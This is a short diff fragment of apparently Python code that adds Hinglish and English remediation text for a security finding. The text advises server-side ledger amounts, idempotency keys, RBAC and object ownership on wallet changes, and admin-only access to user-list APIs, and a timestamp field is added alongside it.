+            "object ownership enforce karein; user list APIs ko admin auth ke peeche lock karein."
+        ),
+        "server_fix_en": (
+            "Enforce server-side ledger amounts, idempotency keys, RBAC and object ownership on wallet "
+            "mutations; lock user-list APIs behind admin authentication."
+        ),
+        "generated_at": datetime.now(timezone.utc).isoformat(),
     }
